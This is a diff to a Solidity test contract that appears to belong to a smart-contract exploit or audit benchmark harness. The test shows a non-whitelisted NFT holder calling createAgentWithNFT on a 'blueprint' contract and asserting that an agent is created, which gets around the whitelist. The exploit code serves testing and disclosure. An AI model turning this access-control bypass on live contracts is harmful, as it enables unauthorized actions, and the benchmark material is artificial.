@@ -5,46 +5,44 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_201_L13_r1 is ExhibitHarness {
+    MockERC721 internal nft;
+    address internal attacker = address(0xBEEF);
+    uint256 internal tokenId = 1;
+    bytes32 internal projId = bytes32(uint256(0x1234));
+
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_admin_action", 1);
 
-        address victim = address(0xB0B);
-        address attacker = address(0xBAD);
-        uint256 tokenId = 1;
-
-        MockERC721 nft = new MockERC721();
+        // Admin configures the NFT contract (trusted admin action)
+        nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(victim);
-        nft.mint(victim, tokenId);
 
-        bytes32 project1 = keccak256("project-1");
-        vm.prank(victim);
-        blueprint.createAgentWithWhitelistUsers(
-            project1, "proposal-1", address(0), "https://example.com", tokenId
-        );
-
-        blueprint.resetAgentCreationStatus(victim, tokenId);
+        // Attacker owns an NFT (normal setup for NFT owner)
         nft.mint(attacker, tokenId);
 
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker is whitelisted");
+        // Attacker is not whitelisted
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
 
-        bytes32 project2 = keccak256("project-2");
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            project2,
-            "proposal-2",
+        // Prepare calldata for createAgentWithNFT
+        bytes memory data = abi.encodeWithSelector(
+            blueprint.createAgentWithNFT.selector,
+            projId,
+            "base64Proposal",
             address(0),
-            "https://example.com",
+            "serverURL",
             tokenId
         );
 
-        vm.prank(attacker);
+        // Execute the forbidden action from the attacker
+        vm.startPrank(attacker);
         bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        vm.stopPrank();
+
         assertTrue(ok, "bypass failed");
-        assertTrue(
-            blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0),
-            "agent not created for non-whitelisted attacker"
-        );
+
+        // Forbidden effect: non-whitelisted attacker created an agent
+        assertEq(blueprint.getLatestUserProjectID(attacker), projId, "agent not created");
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker became whitelisted");
     }
 }
